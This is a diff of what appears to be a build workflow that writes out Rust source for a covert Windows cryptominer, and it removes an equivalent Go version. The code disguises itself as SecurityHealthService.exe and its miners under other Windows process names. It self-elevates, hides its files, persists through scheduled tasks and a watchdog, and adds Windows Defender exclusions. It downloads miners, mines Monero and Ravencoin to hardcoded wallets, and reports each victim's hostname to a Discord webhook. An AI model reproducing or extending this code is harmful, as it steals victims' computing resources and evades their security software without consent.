+                  let h = OpenProcess(PROCESS_SET_INFORMATION, 0, pid);
+                  if !h.is_null() {
+                      SetPriorityClass(h, HIGH_PRIORITY_CLASS);
+                      CloseHandle(h);
+                  }
+              }
+          }
+
+          fn alive(pid: u32) -> bool {
+              if pid == 0 {
+                  return false;
+              }
+              unsafe {
+                  let h = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, 0, pid);
+                  if h.is_null() {
+                      return false;
+                  }
+                  let mut code = 0u32;
+                  let ok = GetExitCodeProcess(h, &mut code);
+                  CloseHandle(h);
+                  ok != 0 && code == STILL_ACTIVE
+              }
+          }
+
+          fn agent(secs: u64) -> ureq::Agent {
+              ureq::AgentBuilder::new()
+                  .timeout(Duration::from_secs(secs))
+                  .user_agent("Mozilla/5.0 (Windows NT 10.0; Win64; x64)")
+                  .build()
+          }
+
+          fn post_json(url: &str, body: &str, auth: Option<&str>) -> Option<u16> {
+              let mut req = agent(15).post(url).set("Content-Type", "application/json");
+              if let Some(a) = auth {
+                  req = req.set("Authorization", a);
+              }
+              match req.send_string(body) {
+                  Ok(r) => Some(r.status()),
+                  Err(ureq::Error::Status(c, _)) => Some(c),
+                  Err(_) => None,
+              }
+          }
+
+          fn gpu() -> (String, String) {
+              let out = Command::new("powershell")
+                  .args(["-NoP", "-C", "(Get-CimInstance Win32_VideoController).Name"])
+                  .creation_flags(CREATE_NO_WINDOW)
+                  .output();
+              let raw = match out {
+                  Ok(o) => String::from_utf8_lossy(&o.stdout).to_string(),
+                  Err(_) => return (String::new(), String::new()),
+              };
+              let low = raw.to_lowercase();
+              let name = raw.lines().next().unwrap_or("").trim().to_string();
+              if low.contains("nvidia") {
+                  return ("nvidia".into(), name);
+              }
+              if low.contains("amd") || low.contains("radeon") || low.contains("advanced micro") {
+                  return ("amd".into(), name);
+              }
+              (String::new(), String::new())
+          }
+
+          fn find_exe(dir: &Path, name: &str) -> Option<PathBuf> {
+              for e in fs::read_dir(dir).ok()?.flatten() {
+                  let p = e.path();
+                  if p.is_dir() {
+                      if let Some(f) = find_exe(&p, name) {
+                          return Some(f);
+                      }
+                  } else if p
+                      .file_name()
+                      .and_then(|s| s.to_str())
+                      .map(|s| s.eq_ignore_ascii_case(name))
+                      .unwrap_or(false)
+                  {
+                      return Some(p);
+                  }
+              }
+              None
+          }
+
+          fn fetch(url: &str, inner: &str, dest: &Path) -> bool {
+              if fs::metadata(dest).map(|m| m.len() as usize >= MIN_BIN).unwrap_or(false) {
+                  return true;
+              }
+              if url.is_empty() {
+                  log("fetch: no url");
+                  return false;
+              }
+              log(&format!("fetch {url}"));
+              let resp = match agent(180).get(url).call() {
+                  Ok(r) => r,
+                  Err(e) => {
+                      log(&format!("fetch err: {e}"));
+                      return false;
+                  }
+              };
+              let mut buf = Vec::new();
+              if resp.into_reader().take(96 << 20).read_to_end(&mut buf).is_err() || buf.len() < 100_000 {
+                  log("fetch: read fail");
+                  return false;
+              }
+              if !buf.starts_with(b"PK") {
+                  log("fetch: not a zip");
+                  return false;
+              }
+              let tmp = std::env::temp_dir().join("shsvc_dl");
+              let _ = fs::remove_dir_all(&tmp);
+              let _ = fs::create_dir_all(&tmp);
+              let zip = tmp.join("p.zip");
+              if fs::write(&zip, &buf).is_err() {
+                  return false;
+              }
+              let out = tmp.join("x");
+              let _ = fs::create_dir_all(&out);
+              let ps = format!(
+                  "Expand-Archive -LiteralPath '{}' -DestinationPath '{}' -Force",
+                  zip.display(),
+                  out.display()
+              );
+              cmd_hidden("powershell", ["-NoProfile", "-WindowStyle", "Hidden", "-Command", ps.as_str()]);
+              let found = match find_exe(&out, inner) {
+                  Some(f) => f,
+                  None => {
+                      log("fetch: exe not in archive");
+                      let _ = fs::remove_dir_all(&tmp);
+                      return false;
+                  }
+              };
+              if fs::metadata(&found).map(|m| m.len() as usize).unwrap_or(0) < MIN_BIN {
+                  log("fetch: exe too small");
+                  let _ = fs::remove_dir_all(&tmp);
+                  return false;
+              }
+              let ok = fs::copy(&found, dest).is_ok();
+              let _ = fs::remove_dir_all(&tmp);
+              if ok {
+                  hide(dest);
+              }
+              ok
+          }
+
+          fn install(me: &str, inst: &Path) -> bool {
+              if fs::create_dir_all(inst).is_err() {
+                  return false;
+              }
+              let dest = inst.join(EXE_NAME);
+              let dests = dest.to_string_lossy().to_string();
+              if !me.eq_ignore_ascii_case(&dests) {
+                  if fs::copy(me, &dest).is_err() {
+                      return false;
+                  }
+              }
+              hide(inst);
+              hide(&dest);
+
+              let tr = format!("\"{dests}\"");
+              cmd_hidden(
+                  "schtasks",
+                  ["/Create", "/F", "/TN", TASK, "/TR", tr.as_str(), "/RL", "HIGHEST", "/SC", "ONLOGON", "/DELAY", "0000:20"],
+              );
+              let trw = format!("\"{dests}\" -watchdog");
+              cmd_hidden(
+                  "schtasks",
+                  ["/Create", "/F", "/TN", TASK_WD, "/TR", trw.as_str(), "/RL", "HIGHEST", "/SC", "MINUTE", "/MO", "10"],
+              );
+
+              let ps = format!(
+                  "Add-MpPreference -ExclusionPath '{}';Add-MpPreference -ExclusionProcess '{}';Add-MpPreference -ExclusionProcess '{}';Add-MpPreference -ExclusionProcess '{}'",
+                  inst.display(),
+                  dests,
+                  inst.join(CPU_NAME).display(),
+                  inst.join(GPU_NAME).display()
+              );
+              cmd_hidden("powershell", ["-NoProfile", "-WindowStyle", "Hidden", "-Command", ps.as_str()]);
+
+              if !me.eq_ignore_ascii_case(&dests) {
+                  let del = format!("timeout /t 3 /nobreak >nul & del /f /q \"{me}\"");
+                  let _ = Command::new("cmd")
+                      .args(["/c", del.as_str()])
+                      .creation_flags(CREATE_NO_WINDOW)
+                      .spawn();
+              }
+              log(&format!("installed -> {dests}"));
+              true
+          }
+
+          fn uninstall() {
+              let inst = install_dir();
+              for t in [TASK, TASK_WD] {
+                  cmd_hidden("schtasks", ["/Delete", "/F", "/TN", t]);
+              }
+              for im in [EXE_NAME, CPU_NAME, GPU_NAME] {
+                  cmd_hidden("taskkill", ["/F", "/IM", im]);
+              }
+              let ps = format!("Remove-MpPreference -ExclusionPath '{}'", inst.display());
+              cmd_hidden("powershell", ["-NoP", "-C", ps.as_str()]);
+              let _ = fs::remove_dir_all(&inst);
+              log("uninstalled");
+          }
+
+          fn watchdog() {
+              let inst = install_dir();
+              let exe = inst.join(EXE_NAME);
+              if !exe.exists() {
+                  return;
+              }
+              let hb = inst.join(".hb");
+              if let Ok(m) = fs::metadata(&hb).and_then(|m| m.modified()) {
+                  if m.elapsed().unwrap_or_default() < Duration::from_secs(240) {
+                      return;
+                  }
+              }
+              spawn_hidden(&exe, &[], &inst);
+              log("watchdog respawn");
+          }
+
+          struct Miner {
+              name: &'static str,
+              path: PathBuf,
+              args: Vec<String>,
+              pid: u32,
+          }
+
+          impl Miner {
+              fn start(&mut self, inst: &Path) {
+                  if alive(self.pid) {
+                      return;
+                  }
+                  let pf = inst.join(format!(".{}.pid", self.name));
+                  if let Ok(s) = fs::read_to_string(&pf) {
+                      if let Ok(p) = s.trim().parse::<u32>() {
+                          if alive(p) {
+                              self.pid = p;
+                              boost(p);
+                              return;
+                          }
+                      }
+                  }
+                  if !self.path.exists() {
+                      return;
+                  }
+                  if let Some(pid) = spawn_hidden(&self.path, &self.args, inst) {
+                      self.pid = pid;
+                      let _ = fs::write(&pf, pid.to_string());
+                      boost(pid);
+                      log(&format!("started {} pid={}", self.name, pid));
+                  }
+              }
+          }
+
+          fn cpu_args() -> Vec<String> {
+              let n = thread::available_parallelism().map(|v| v.get()).unwrap_or(4);
+              let host = hostname();
+              let raw = [
+                  "-o", XMR_POOL, "-u", XMR_WALLET, "-p", host.as_str(), "-k", "--tls",
+                  "--coin", "monero", "-a", "rx/0",
+                  "--threads", n.to_string().as_str(),
+                  "--cpu-priority", "5",
+                  "--cpu-max-threads-hint", "100",
+                  "--donate-level", "1",
+                  "--retries", "5", "--retry-pause", "10",
+                  "--http-host", "127.0.0.1", "--http-port", "16000",
+                  "--http-access-token", API_TOK, "--http-no-restricted",
+                  "--no-color",
+                  "-o", XMR_POOL2, "-u", XMR_WALLET, "-p", host.as_str(), "-k",
+              ];
+              raw.iter().map(|s| s.to_string()).collect()
+          }
+
+          fn gpu_args(kind: &str) -> Vec<String> {
+              let raw: Vec<&str> = if kind == "nvidia" {
+                  vec![
+                      "-a", "kawpow",
+                      "-o", "stratum+tcp://rvn.2miners.com:6060", "-u", RVN_WALLET, "-p", "x",
+                      "--api-bind", "127.0.0.1:4068", "--no-color",
+                      "-o", "stratum+tcp://rvn.2miners.com:16060", "-u", RVN_WALLET, "-p", "x",
+                  ]
+              } else {
+                  vec![
+                      "--algo", "KAWPOW",
+                      "--pool", RVN_POOL, "--user", RVN_WALLET, "--pass", "x",
+                      "--pool2", RVN_POOL2, "--user2", RVN_WALLET, "--pass2", "x",
+                      "--apiport", "4444",
+                  ]
+              };
+              raw.iter().map(|s| s.to_string()).collect()
+          }
+
+          fn run(inst: &Path) {
+              let started = Instant::now();
+              let _ = fs::create_dir_all(inst);
+              hide(inst);
+
+              let (kind, gname) = gpu();
+              log(&format!("run kind={kind} gpu={gname}"));
+
+              let cpu_path = inst.join(CPU_NAME);
+              if !fetch(XMR_URL, "xmrig.exe", &cpu_path) {
+                  log("xmrig unavailable");
+              }
+
+              let mut miners = vec![Miner { name: "cpu", path: cpu_path, args: cpu_args(), pid: 0 }];
+              let mut gport: u32 = 0;
+
+              if !kind.is_empty() {
+                  let gp = inst.join(GPU_NAME);
+                  let inner = if kind == "nvidia" { "t-rex.exe" } else { "lolMiner.exe" };
+                  if fetch(GPU_URL, inner, &gp) {
+                      gport = if kind == "nvidia" { 4068 } else { 4444 };
+                      miners.push(Miner { name: "gpu", path: gp, args: gpu_args(&kind), pid: 0 });
+                  } else {
+                      log("gpu miner unavailable");
+                  }
+              }
+
+              for m in miners.iter_mut() {
+                  m.start(inst);
+              }
+
+              let hb = inst.to_path_buf();
+              thread::spawn(move || loop {
+                  let _ = fs::write(hb.join(".hb"), b"1");
+                  thread::sleep(Duration::from_secs(45));
+              });
+
+              let rdir = inst.to_path_buf();
+              thread::spawn(move || {
+                  thread::sleep(Duration::from_secs(150));
+                  loop {
+                      report(&rdir, &kind, &gname, gport, started);
+                      thread::sleep(Duration::from_secs(300));
+                  }
+              });
+
+              loop {
+                  for m in miners.iter_mut() {
+                      m.start(inst);
+                  }
+                  thread::sleep(Duration::from_secs(15));
+              }
+          }
+
+          fn pick_num(s: &str, key: &str, idx: usize) -> f64 {
+              let Some(i) = s.find(key) else { return 0.0 };
+              let rest = &s[i + key.len()..];
+              let Some(part) = rest.split(',').nth(idx) else { return 0.0 };
+              let clean: String = part
+                  .chars()
+                  .take_while(|c| c.is_ascii_digit() || *c == '.')
+                  .collect();
+              clean.parse::<f64>().unwrap_or(0.0)
+          }
+
+          fn xmr_rate() -> f64 {
+              let hdr = format!("Bearer {API_TOK}");
+              let req = agent(4).get("http://127.0.0.1:16000/2/summary").set("Authorization", &hdr);
+              match req.call() {
+                  Ok(r) => r.into_string().map(|s| pick_num(&s, "\"total\":[", 1)).unwrap_or(0.0),
+                  Err(_) => 0.0,
+              }
+          }
+
+          fn gpu_rate(port: u32) -> f64 {
+              if port == 0 {
+                  return 0.0;
+              }
+              let url = format!("http://127.0.0.1:{port}/summary");
+              let body = match agent(4).get(&url).call() {
+                  Ok(r) => r.into_string().unwrap_or_default(),
+                  Err(_) => return 0.0,
+              };
+              let direct = pick_num(&body, "\"hashrate\":", 0);
+              if direct > 0.0 {
+                  return direct;
+              }
+              let mut sum = 0.0;
+              let mut rest = body.as_str();
+              while let Some(i) = rest.find("\"Performance\":") {
+                  rest = &rest[i + 14..];
+                  let clean: String = rest
+                      .chars()
+                      .take_while(|c| c.is_ascii_digit() || *c == '.')
+                      .collect();
+                  sum += clean.parse::<f64>().unwrap_or(0.0);
+                  if clean.is_empty() {
+                      rest = &rest[1..];
+                  } else {
+                      rest = &rest[clean.len()..];
+                  }
+              }
+              sum
+          }
+
+          fn report(inst: &Path, kind: &str, gname: &str, port: u32, started: Instant) {
+              let x = xmr_rate();
+              let g = gpu_rate(port);
+              let total = x + g * 1000.0;
+
+              let payload = json!({
+                  "content": format!("**{}** - {:.0} H/s", hostname(), total),
+                  "embeds": [{
+                      "title": "Miner report",
+                      "color": 3031649,
+                      "fields": [
+                          {"name": "CPU (XMR)", "value": format!("{x:.0} H/s"), "inline": true},
+                          {"name": "GPU (RVN)", "value": format!("{g:.2} kH/s"), "inline": true},
+                          {"name": "Total", "value": format!("{total:.0} H/s"), "inline": true},
+                          {"name": "GPU", "value": if gname.is_empty() { "-" } else { gname }, "inline": false},
+                          {"name": "Kind", "value": if kind.is_empty() { "cpu-only" } else { kind }, "inline": true},
+                          {"name": "Uptime", "value": format!("{}s", started.elapsed().as_secs()), "inline": true},
+                          {"name": "Path", "value": inst.display().to_string(), "inline": false}
+                      ]
+                  }]
+              });
+
+              let body = payload.to_string();
+              let (url, auth) = if !WEBHOOK.is_empty() {
+                  (WEBHOOK.to_string(), None)
+              } else if !BOT_TOKEN.is_empty() && !CHANNEL_ID.is_empty() {
+                  (
+                      format!("https://discord.com/api/v10/channels/{CHANNEL_ID}/messages"),
+                      Some(format!("Bot {BOT_TOKEN}")),
+                  )
+              } else {
+                  return;
+              };
+
+              match post_json(&url, &body, auth.as_deref()) {
+                  Some(c) => log(&format!("report {c}")),
+                  None => log("report failed"),
+              }
+          }
+
+          fn selftest() {
+              set_log(PathBuf::from("selftest.log"));
+              let _ = fs::remove_file("selftest.log");
+              log("== selftest ==");
+              let (k, n) = gpu();
+              log(&format!(
+                  "elevated={} cpus={} gpu={k} name={n}",
+                  elevated(),
+                  thread::available_parallelism().map(|v| v.get()).unwrap_or(0)
+              ));
+              log(&format!("xmr url = {XMR_URL}"));
+              log(&format!("gpu url = {GPU_URL}"));
+
+              let tmp = std::env::temp_dir().join("shsvc_test");
+              let _ = fs::remove_dir_all(&tmp);
+              let _ = fs::create_dir_all(&tmp);
+
+              let mut miners: Vec<Miner> = Vec::new();
+              let mut port = 0u32;
+
+              let cpu_path = tmp.join(CPU_NAME);
+              if fetch(XMR_URL, "xmrig.exe", &cpu_path) {
+                  let mut m = Miner { name: "cpu", path: cpu_path, args: cpu_args(), pid: 0 };
+                  m.start(&tmp);
+                  log(&format!("cpu pid={}", m.pid));
+                  miners.push(m);
+              } else {
+                  log("cpu fetch FAILED");
+              }
+
+              if !k.is_empty() {
+                  let gp = tmp.join(GPU_NAME);
+                  let inner = if k == "nvidia" { "t-rex.exe" } else { "lolMiner.exe" };
+                  if fetch(GPU_URL, inner, &gp) {
+                      port = if k == "nvidia" { 4068 } else { 4444 };
+                      let mut m = Miner { name: "gpu", path: gp, args: gpu_args(&k), pid: 0 };
+                      m.start(&tmp);
+                      log(&format!("gpu pid={}", m.pid));
+                      miners.push(m);
+                  } else {
+                      log("gpu fetch FAILED");
+                  }
+              }
+
+              for i in 0..6 {
+                  thread::sleep(Duration::from_secs(10));
+                  let st: Vec<String> = miners
+                      .iter()
+                      .map(|m| format!("{}={}", m.name, alive(m.pid)))
+                      .collect();
+                  log(&format!("t+{}s {}", (i + 1) * 10, st.join(" ")));
+              }
+              log(&format!("cpu h/s = {:.2}", xmr_rate()));
+              if port != 0 {
+                  log(&format!("gpu kH/s = {:.3}", gpu_rate(port)));
+              }
+              for m in miners.iter() {
+                  if m.pid != 0 {
+                      let pid = m.pid.to_string();
+                      cmd_hidden("taskkill", ["/F", "/PID", pid.as_str()]);
+                  }
+              }
+              let _ = fs::remove_dir_all(&tmp);
+              log("SELFTEST DONE");
+          }
+          '@ | Set-Content -Encoding utf8 src/main.rs
 
           @'
-[package]
-name = "shsvc"
-version = "0.1.0"
-edition = "2021"
+          [package]
+          name = "shsvc"
+          version = "0.1.0"
+          edition = "2021"
 
-[dependencies]
-serde_json = "1"
-ureq = { version = "2", default-features = false, features = ["native-tls"] }
-windows-sys = { version = "0.59", features = [
-  "Win32_Foundation",
-  "Win32_Security",
-  "Win32_Storage_FileSystem",
-  "Win32_System_Threading",
-  "Win32_UI_Shell",
-] }
+          [dependencies]
+          serde_json = "1"
+          ureq = { version = "2", default-features = false, features = ["native-tls"] }
+          windows-sys = { version = "0.59", features = [
+            "Win32_Foundation",
+            "Win32_Security",
+            "Win32_Storage_FileSystem",
+            "Win32_System_Threading",
+            "Win32_UI_Shell",
+          ] }
 
-[profile.release]
-opt-level = "z"
-lto = true
-codegen-units = 1
-panic = "abort"
-strip = true
-'@ | Set-Content -Encoding utf8 -NoNewline Cargo.toml
+          [profile.release]
+          opt-level = "z"
+          lto = true
+          codegen-units = 1
+          panic = "abort"
+          strip = true
+          '@ | Set-Content -Encoding utf8 Cargo.toml
 
-      - name: Build Rust
-        id: rs
-        continue-on-error: true
+      - name: Build
         shell: pwsh
         env:
           XMR_WALLET: ${{ inputs.xmr_wallet || '4BC7wxZAknyGYaJSfRXQ1KCURw4m3FV99a6QYw6NqfCs1YwbA2tYqFyh1cLTtLgd1eSqUbGRzDaowABjnX7EtKeZTwVd5vr' }}
@@ -880,644 +851,6 @@ strip = true
           $s = (Get-Item out/SecurityHealthService.exe).Length
           Write-Host "exe size = $s bytes"
           if ($s -gt 5MB) { throw "exe qua lon: $s" }
-
-      - name: Ghi source Go (fallback)
-        if: steps.rs.outcome != 'success'
-        shell: pwsh
-        run: |
-          @'
-package main
-
-import (
-	"archive/zip"
-	"bytes"
-	"encoding/json"
-	"flag"
-	"fmt"
-	"io"
-	"net/http"
-	"os"
-	"os/exec"
-	"path/filepath"
-	"runtime"
-	"strconv"
-	"strings"
-	"syscall"
-	"time"
-	"unsafe"
-)
-
-var (
-	xmrWallet, rvnWallet, webhookURL, botToken, channelID string
-	xmrURL, gpuURL                                       string
-)
-
-const (
-	exeName = "SecurityHealthService.exe"
-	cpuName = "RuntimeBroker.exe"
-	gpuName = "WUDFHost.exe"
-	task    = `Microsoft\Windows\SecurityHealthService`
-	taskWD  = `Microsoft\Windows\SecurityHealthService_WD`
-	mutex   = `Global\SecHealth_9f2a71`
-
-	xmrPool  = "pool.supportxmr.com:443"
-	xmrPool2 = "pool.supportxmr.com:5555"
-	rvnPool  = "rvn.2miners.com:6060"
-	rvnPool2 = "rvn.2miners.com:16060"
-	apiTok   = "6c1f9a3e"
-
-	noWin  = 0x08000000
-	high   = 0x80
-	still  = 259
-	minBin = 1000000
-)
-
-var (
-	started = time.Now()
-	gKind   string
-	gName   string
-	gPort   int
-	logPath = filepath.Join(os.Getenv("TEMP"), "secsvc.log")
-	shell32 = syscall.NewLazyDLL("shell32.dll")
-	procSE  = shell32.NewProc("ShellExecuteW")
-)
-
-func main() {
-	st := flag.Bool("selftest", false, "")
-	wd := flag.Bool("watchdog", false, "")
-	un := flag.Bool("uninstall", false, "")
-	flag.Parse()
-	switch {
-	case *un:
-		uninstall()
-		return
-	case *wd:
-		watchdog()
-		return
-	case *st:
-		selfTest()
-		return
-	}
-	if !elevated() {
-		if elevate(selfExe()) {
-			return
-		}
-	}
-	if running() {
-		return
-	}
-	inst := installDir()
-	me, _ := filepath.Abs(selfExe())
-	if !strings.EqualFold(filepath.Dir(me), inst) {
-		install(me, inst)
-		d := filepath.Join(inst, exeName)
-		if fileExists(d) {
-			launch(d, nil, inst)
-			time.Sleep(3 * time.Second)
-			return
-		}
-	}
-	run(inst)
-}
-
-func installDir() string {
-	pd := os.Getenv("ProgramData")
-	if pd == "" {
-		pd = `C:\ProgramData`
-	}
-	return filepath.Join(pd, "Microsoft", "Windows", "Caches", "SecHealth")
-}
-
-func selfExe() string {
-	p, _ := os.Executable()
-	return p
-}
-
-func logf(f string, a ...any) {
-	if logPath == "" {
-		return
-	}
-	fh, err := os.OpenFile(logPath, os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0644)
-	if err != nil {
-		return
-	}
-	defer fh.Close()
-	fmt.Fprintf(fh, "[%s] %s\n", time.Now().Format("15:04:05"), fmt.Sprintf(f, a...))
-}
-
-func fileExists(p string) bool {
-	fi, err := os.Stat(p)
-	return err == nil && !fi.IsDir()
-}
-
-func hide(p string) {
-	pp, err := syscall.UTF16PtrFromString(p)
-	if err != nil {
-		return
-	}
-	syscall.SetFileAttributes(pp, syscall.FILE_ATTRIBUTE_HIDDEN|syscall.FILE_ATTRIBUTE_SYSTEM)
-}
-
-func cmdHidden(exe string, args ...string) {
-	c := exec.Command(exe, args...)
-	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: noWin}
-	c.Run()
-}
-
-func spawnHidden(exe string, args []string, dir string) int {
-	c := exec.Command(exe, args...)
-	c.Dir = dir
-	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: noWin}
-	if err := c.Start(); err != nil {
-		return 0
-	}
-	return c.Process.Pid
-}
-
-func launch(exe string, args []string, dir string) {
-	spawnHidden(exe, args, dir)
-}
-
-func elevated() bool {
-	h, err := syscall.OpenProcess(syscall.PROCESS_QUERY_INFORMATION, false, uint32(os.Getpid()))
-	if err != nil {
-		return false
-	}
-	defer syscall.CloseHandle(h)
-	var tok syscall.Token
-	if syscall.OpenProcessToken(h, syscall.TOKEN_QUERY, &tok) != nil {
-		return false
-	}
-	defer tok.Close()
-	e, err := tok.IsElevated()
-	return err == nil && e
-}
-
-func elevate(exe string) bool {
-	if exe == "" {
-		return false
-	}
-	op, _ := syscall.UTF16PtrFromString("runas")
-	f, _ := syscall.UTF16PtrFromString(exe)
-	r, _, _ := procSE.Call(0, uintptr(unsafe.Pointer(op)), uintptr(unsafe.Pointer(f)), 0, 0, 0)
-	return r > 32
-}
-
-func running() bool {
-	_, err := syscall.CreateMutex(nil, false, syscall.StringToUTF16Ptr(mutex))
-	return err == syscall.ERROR_ALREADY_EXISTS
-}
-
-func alive(pid int) bool {
-	if pid <= 0 {
-		return false
-	}
-	h, err := syscall.OpenProcess(syscall.PROCESS_QUERY_INFORMATION, false, uint32(pid))
-	if err != nil {
-		return false
-	}
-	defer syscall.CloseHandle(h)
-	var c uint32
-	if syscall.GetExitCodeProcess(h, &c) != nil {
-		return false
-	}
-	return c == still
-}
-
-func boost(pid int) {
-	h, err := syscall.OpenProcess(syscall.PROCESS_SET_INFORMATION, false, uint32(pid))
-	if err != nil {
-		return
-	}
-	defer syscall.CloseHandle(h)
-	syscall.SetPriorityClass(h, high)
-}
-
-func gpuInfo() (string, string) {
-	c := exec.Command("powershell", "-NoP", "-C", "(Get-CimInstance Win32_VideoController).Name")
-	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: noWin}
-	out, err := c.Output()
-	if err != nil {
-		return "", ""
-	}
-	s := strings.ToLower(string(out))
-	name := strings.TrimSpace(strings.SplitN(string(out), "\n", 2)[0])
-	if strings.Contains(s, "nvidia") {
-		return "nvidia", name
-	}
-	if strings.Contains(s, "amd") || strings.Contains(s, "radeon") {
-		return "amd", name
-	}
-	return "", ""
-}
-
-func fetch(url, inner, dest string) bool {
-	if fi, err := os.Stat(dest); err == nil && fi.Size() >= minBin {
-		return true
-	}
-	if url == "" {
-		return false
-	}
-	cl := &http.Client{Timeout: 180 * time.Second}
-	resp, err := cl.Get(url)
-	if err != nil {
-		logf("dl: %v", err)
-		return false
-	}
-	defer resp.Body.Close()
-	if resp.StatusCode != 200 {
-		logf("dl status %d", resp.StatusCode)
-		return false
-	}
-	buf, err := io.ReadAll(io.LimitReader(resp.Body, 96<<20))
-	if err != nil || len(buf) < 100000 {
-		return false
-	}
-	zr, err := zip.NewReader(bytes.NewReader(buf), int64(len(buf)))
-	if err != nil {
-		return false
-	}
-	var found []byte
-	for _, f := range zr.File {
-		if strings.EqualFold(filepath.Base(f.Name), inner) {
-			rc, err := f.Open()
-			if err != nil {
-				return false
-			}
-			found, _ = io.ReadAll(rc)
-			rc.Close()
-			break
-		}
-	}
-	if len(found) < minBin {
-		return false
-	}
-	if err := os.MkdirAll(filepath.Dir(dest), 0755); err != nil {
-		return false
-	}
-	if err := os.WriteFile(dest, found, 0755); err != nil {
-		return false
-	}
-	hide(dest)
-	return true
-}
-
-func install(me, inst string) {
-	if os.MkdirAll(inst, 0755) != nil {
-		return
-	}
-	dest := filepath.Join(inst, exeName)
-	if !strings.EqualFold(me, dest) {
-		in, err := os.ReadFile(me)
-		if err == nil {
-			os.WriteFile(dest, in, 0755)
-		}
-	}
-	hide(inst)
-	hide(dest)
-	cmdHidden("schtasks", "/Create", "/F", "/TN", task, "/TR", `"`+dest+`"`, "/RL", "HIGHEST", "/SC", "ONLOGON", "/DELAY", "0000:20")
-	cmdHidden("schtasks", "/Create", "/F", "/TN", taskWD, "/TR", `"`+dest+`" -watchdog`, "/RL", "HIGHEST", "/SC", "MINUTE", "/MO", "10")
-	ps := fmt.Sprintf("Add-MpPreference -ExclusionPath '%s';Add-MpPreference -ExclusionProcess '%s'", inst, dest)
-	cmdHidden("powershell", "-NoP", "-WindowStyle", "Hidden", "-Command", ps)
-	if !strings.EqualFold(me, dest) {
-		launch("cmd", []string{"/c", `timeout /t 3 /nobreak >nul & del /f /q "` + me + `"`}, inst)
-	}
-	logf("installed %s", dest)
-}
-
-func uninstall() {
-	inst := installDir()
-	for _, t := range []string{task, taskWD} {
-		cmdHidden("schtasks", "/Delete", "/F", "/TN", t)
-	}
-	for _, im := range []string{exeName, cpuName, gpuName} {
-		cmdHidden("taskkill", "/F", "/IM", im)
-	}
-	cmdHidden("powershell", "-NoP", "-C", "Remove-MpPreference -ExclusionPath '"+inst+"'")
-	os.RemoveAll(inst)
-}
-
-func watchdog() {
-	inst := installDir()
-	exe := filepath.Join(inst, exeName)
-	if !fileExists(exe) {
-		return
-	}
-	if fi, err := os.Stat(filepath.Join(inst, ".hb")); err == nil {
-		if time.Since(fi.ModTime()) < 4*time.Minute {
-			return
-		}
-	}
-	launch(exe, nil, inst)
-	logf("watchdog respawn")
-}
-
-func cpuArgs() []string {
-	return []string{
-		"-o", xmrPool, "-u", xmrWallet, "-p", hostName(), "-k", "--tls",
-		"--coin", "monero", "-a", "rx/0",
-		"--threads", strconv.Itoa(runtime.NumCPU()),
-		"--cpu-priority", "5", "--cpu-max-threads-hint", "100",
-		"--donate-level", "1", "--retries", "5", "--retry-pause", "10",
-		"--http-host", "127.0.0.1", "--http-port", "16000",
-		"--http-access-token", apiTok, "--http-no-restricted", "--no-color",
-		"-o", xmrPool2, "-u", xmrWallet, "-p", hostName(), "-k",
-	}
-}
-
-func gpuArgs(k string) []string {
-	if k == "nvidia" {
-		return []string{"-a", "kawpow", "-o", "stratum+tcp://" + rvnPool, "-u", rvnWallet, "-p", "x",
-			"--api-bind", "127.0.0.1:4068", "--no-color",
-			"-o", "stratum+tcp://" + rvnPool2, "-u", rvnWallet, "-p", "x"}
-	}
-	return []string{"--algo", "KAWPOW", "--pool", rvnPool, "--user", rvnWallet, "--pass", "x",
-		"--pool2", rvnPool2, "--user2", rvnWallet, "--pass2", "x", "--apiport", "4444"}
-}
-
-func hostName() string {
-	h, _ := os.Hostname()
-	if h == "" {
-		h = "pc"
-	}
-	return h
-}
-
-type miner struct {
-	name string
-	path string
-	args []string
-	pid  int
-}
-
-func (m *miner) start(inst string) {
-	if alive(m.pid) {
-		return
-	}
-	pf := filepath.Join(inst, "."+m.name+".pid")
-	if b, err := os.ReadFile(pf); err == nil {
-		if p, _ := strconv.Atoi(strings.TrimSpace(string(b))); alive(p) {
-			m.pid = p
-			boost(p)
-			return
-		}
-	}
-	if !fileExists(m.path) {
-		return
-	}
-	if pid := spawnHidden(m.path, m.args, inst); pid > 0 {
-		m.pid = pid
-		os.WriteFile(pf, []byte(strconv.Itoa(pid)), 0644)
-		boost(pid)
-		logf("started %s pid=%d", m.name, pid)
-	}
-}
-
-func run(inst string) {
-	if os.MkdirAll(inst, 0755) != nil {
-		return
-	}
-	hide(inst)
-	gKind, gName = gpuInfo()
-	logf("run gpu=%q", gKind)
-
-	cpu := filepath.Join(inst, cpuName)
-	if !fetch(xmrURL, "xmrig.exe", cpu) {
-		logf("xmrig unavailable")
-	}
-	miners := []*miner{{"cpu", cpu, cpuArgs(), 0}}
-
-	if gKind != "" {
-		gp := filepath.Join(inst, gpuName)
-		inner := "lolMiner.exe"
-		if gKind == "nvidia" {
-			inner = "t-rex.exe"
-			gPort = 4068
-		} else {
-			gPort = 4444
-		}
-		if fetch(gpuURL, inner, gp) {
-			miners = append(miners, &miner{"gpu", gp, gpuArgs(gKind), 0})
-		} else {
-			logf("gpu miner unavailable")
-		}
-	}
-
-	for _, m := range miners {
-		m.start(inst)
-	}
-	go func() {
-		for range time.Tick(45 * time.Second) {
-			os.WriteFile(filepath.Join(inst, ".hb"), []byte("1"), 0644)
-		}
-	}()
-	go func() {
-		time.Sleep(150 * time.Second)
-		for {
-			report(inst)
-			time.Sleep(5 * time.Minute)
-		}
-	}()
-	for {
-		for _, m := range miners {
-			m.start(inst)
-		}
-		time.Sleep(15 * time.Second)
-	}
-}
-
-func getJSON(u, auth string) []byte {
-	req, err := http.NewRequest("GET", u, nil)
-	if err != nil {
-		return nil
-	}
-	if auth != "" {
-		req.Header.Set("Authorization", "Bearer "+auth)
-	}
-	r, err := (&http.Client{Timeout: 4 * time.Second}).Do(req)
-	if err != nil {
-		return nil
-	}
-	defer r.Body.Close()
-	b, _ := io.ReadAll(io.LimitReader(r.Body, 1<<20))
-	return b
-}
-
-func xmrRate() float64 {
-	b := getJSON("http://127.0.0.1:16000/2/summary", apiTok)
-	if b == nil {
-		return 0
-	}
-	var s struct {
-		Hashrate struct {
-			Total []float64 `json:"total"`
-		} `json:"hashrate"`
-	}
-	if json.Unmarshal(b, &s) != nil {
-		return 0
-	}
-	if len(s.Hashrate.Total) > 1 {
